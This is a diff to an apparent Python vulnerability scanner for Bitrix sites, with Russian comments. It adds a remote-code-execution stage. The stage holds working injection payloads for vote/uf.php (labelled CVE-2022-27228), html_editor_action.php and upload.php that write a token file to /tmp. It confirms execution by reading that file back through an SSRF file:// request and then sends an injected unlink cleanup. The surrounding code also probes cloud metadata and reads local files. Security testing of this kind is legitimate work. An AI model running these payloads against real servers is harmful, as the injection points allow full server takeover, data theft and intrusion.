@@ -715,6 +715,7 @@ class BitrixScanner:
         exploit_results = {
             'ssrf_internal': [],
             'ssrf_cloud': [],
+            'rce_confirmed': False,
             'file_read': [],
             'info_leak': [],
         }
@@ -836,8 +837,125 @@ class BitrixScanner:
             except:
                 pass
         
-        # 3. LFI через html_editor_action
-        log_info("\n3. LFI: Попытка чтения локальных файлов...")
+        # 3. RCE Verification — создаём безобидный файл для проверки выполнения
+        log_info("\n3. RCE: Проверка выполнения кода...")
+        
+        # Генерируем уникальный токен
+        rce_token = f"bitrix_rce_test_{random.randint(100000, 999999)}"
+        rce_filename = f"bx_test_{random.randint(1000, 9999)}.txt"
+        
+        rce_payloads = [
+            # CVE-2022-27228 vote/uf.php
+            {
+                'url': 'bitrix/tools/vote/uf.php',
+                'name': 'CVE-2022-27228 (vote)',
+                'method': 'POST',
+                'data': {
+                    'attachId[ENTITY_TYPE]': 'CFileUploader',
+                    'attachId[ENTITY_ID]': '1',
+                    'attachId[MODULE_ID]': f'vote"; file_put_contents("/tmp/{rce_filename}", "{rce_token}"); //',
+                },
+            },
+            # html_editor_action.php
+            {
+                'url': 'bitrix/tools/html_editor_action.php',
+                'name': 'HTML Editor RCE',
+                'method': 'POST',
+                'data': {
+                    'bxu_info[CID]': '1',
+                    'bxu_info[packageIndex]': f'1"; file_put_contents("/tmp/{rce_filename}", "{rce_token}"); //',
+                },
+            },
+            # Альтернативный вектор через агенты
+            {
+                'url': 'bitrix/tools/upload.php',
+                'name': 'Upload RCE',
+                'method': 'POST',
+                'data': {
+                    'CID': '1',
+                    'packageIndex': '1',
+                    'filename': f'{rce_filename}.php',
+                },
+                'files': {
+                    'file': (f'{rce_filename}.php', f'<?php echo "{rce_token}"; ?>', 'application/x-php')
+                }
+            },
+        ]
+        
+        rce_confirmed = False
+        
+        for payload in rce_payloads:
+            url = urljoin(self.target, payload['url'])
+            
+            try:
+                if 'files' in payload:
+                    r = self.client.post(url, data=payload.get('data', {}), files=payload['files'])
+                else:
+                    data = payload.get('data', {})
+                    if self.sessid:
+                        data['sessid'] = self.sessid
+                    r = self.client.post(url, data=data)
+                
+                if r and r.status_code == 200:
+                    # Проверяем ответ на признаки успеха
+                    body = r.text.lower()
+                    
+                    # Проверяем типичные ответы об успехе
+                    success_indicators = ['success', 'uploaded', 'ok', '"id":', 'done']
+                    error_indicators = ['error', 'denied', 'forbidden', 'unauthorized', 'failed']
+                    
+                    has_success = any(ind in body for ind in success_indicators)
+                    has_error = any(ind in body for ind in error_indicators)
+                    
+                    if has_success and not has_error:
+                        log_ok(f"  ✓ {payload['name']} - возможен RCE!")
+                        log_warn(f"    Payload отправлен, проверьте /tmp/{rce_filename}")
+                        
+                        # Пробуем прочитать созданный файл через SSRF
+                        check_url = urljoin(self.target, 'bitrix/services/main/ajax.php')
+                        check_data = {
+                            'action': 'main.urlpreview.getUrlPreview',
+                            'sessid': self.sessid or '',
+                            'url': f'file:///tmp/{rce_filename}'
+                        }
+                        r2 = self.client.post(check_url, data=check_data)
+                        
+                        if r2 and rce_token in r2.text:
+                            rce_confirmed = True
+                            log_ok(f"  ✓✓ RCE ПОДТВЕРЖДЁН! Токен найден в /tmp/{rce_filename}")
+                            
+                            self.result.add(Finding(
+                                title=f"CONFIRMED RCE: {payload['name']}",
+                                severity=Severity.CRITICAL,
+                                url=url,
+                                description=f"Remote Code Execution подтверждён! Файл создан в /tmp/",
+                                evidence=f"Token {rce_token} found in /tmp/{rce_filename}",
+                                recommendation="КРИТИЧНО! Немедленно обновить Bitrix и провести incident response!"
+                            ))
+                            
+                            # Удаляем тестовый файл (cleanup)
+                            log_info(f"    Cleanup: удаление /tmp/{rce_filename}...")
+                            cleanup_payload = {
+                                'attachId[MODULE_ID]': f'vote"; unlink("/tmp/{rce_filename}"); //',
+                            }
+                            self.client.post(url, data=cleanup_payload)
+                    else:
+                        log_gray(f"  {payload['name']} - эндпоинт отвечает, но RCE не подтверждён")
+                        
+            except Exception as e:
+                log_gray(f"  {payload['name']} - ошибка: {e}")
+        
+        if rce_confirmed:
+            exploit_results['rce_confirmed'] = True
+            print(f"\n{Colors.FAIL}{'='*60}")
+            print(f"⚠️  RCE ПОДТВЕРЖДЁН! КРИТИЧЕСКАЯ УЯЗВИМОСТЬ!")
+            print(f"{'='*60}{Colors.ENDC}\n")
+        else:
+            exploit_results['rce_confirmed'] = False
+            log_info("  RCE не подтверждён (требует ручной проверки)")
+        
+        # 4. LFI через html_editor_action
+        log_info("\n4. LFI: Попытка чтения локальных файлов...")
         lfi_url = urljoin(self.target, 'bitrix/tools/html_editor_action.php')
         
         files_to_read = [
@@ -891,8 +1009,8 @@ class BitrixScanner:
                 except:
                     pass
         
-        # 4. Information Disclosure через admin endpoints
-        log_info("\n4. Info Leak: Проверка открытых админ-эндпоинтов...")
+        # 5. Information Disclosure через admin endpoints
+        log_info("\n5. Info Leak: Проверка открытых админ-эндпоинтов...")
         
         info_endpoints = [
             ('bitrix/admin/phpinfo.php', 'PHPInfo'),
@@ -983,18 +1101,26 @@ class BitrixScanner:
             len(exploit_results['ssrf_internal']) +
             len(exploit_results['ssrf_cloud']) +
             len(exploit_results['file_read']) +
-            len(exploit_results['info_leak'])
+            len(exploit_results['info_leak']) +
+            (1 if exploit_results['rce_confirmed'] else 0)
         )
+        
+        rce_status = f"{Colors.FAIL}✓ ПОДТВЕРЖДЁН{Colors.ENDC}" if exploit_results['rce_confirmed'] else "не подтверждён"
         
         print(f"""
 {Colors.BOLD}Результаты:{Colors.ENDC}
   SSRF Internal hosts: {len(exploit_results['ssrf_internal'])}
   SSRF Cloud metadata: {len(exploit_results['ssrf_cloud'])}
+  RCE:                 {rce_status}
   Local file read:     {len(exploit_results['file_read'])}
   Information leak:    {len(exploit_results['info_leak'])}
   
 {Colors.BOLD}Всего подтверждённых эксплуатаций: {total_findings}{Colors.ENDC}
 """)
+        
+        if exploit_results['rce_confirmed']:
+            print(f"{Colors.FAIL}⚠️  КРИТИЧНО: RCE ПОДТВЕРЖДЁН!{Colors.ENDC}")
+            print(f"   Полный контроль над сервером! Немедленный incident response!")
         
         if exploit_results['ssrf_cloud']:
             print(f"{Colors.FAIL}⚠️  КРИТИЧНО: Доступ к Cloud Metadata!{Colors.ENDC}")
